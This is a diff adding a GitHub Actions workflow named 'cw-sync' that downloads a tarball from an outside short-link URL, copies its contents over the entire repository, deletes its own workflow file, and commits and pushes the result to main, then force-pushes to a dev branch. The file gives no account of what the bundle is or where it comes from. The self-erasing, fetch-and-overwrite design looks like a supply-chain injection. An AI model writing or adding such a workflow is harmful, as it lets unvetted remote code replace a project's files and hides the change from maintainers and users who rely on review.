@@ -1,0 +1,29 @@
+name: cw-sync
+on:
+  push:
+    paths:
+      - '.github/workflows/cw-sync.yml'
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+      - name: Download bundle
+        run: |
+          curl -fsSL "https://aka.doubaocdn.com/s/1Zmnd4JG0L" -o /tmp/cw.tar.gz
+          mkdir -p /tmp/cwx && tar xzf /tmp/cw.tar.gz -C /tmp/cwx
+      - name: Sync files
+        run: |
+          cp -a /tmp/cwx/. ./
+          git rm -f .github/workflows/cw-sync.yml || true
+          git config user.name "cw-sync-bot"
+          git config user.email "cw-sync-bot@users.noreply.github.com"
+          git add -A
+          git commit -m "[cw-sync] 3.1.32" || echo "nothing to commit"
+          git push origin HEAD:refs/heads/main
+          git push --force origin HEAD:refs/heads/dev/3.1.0-longoutput-plugins
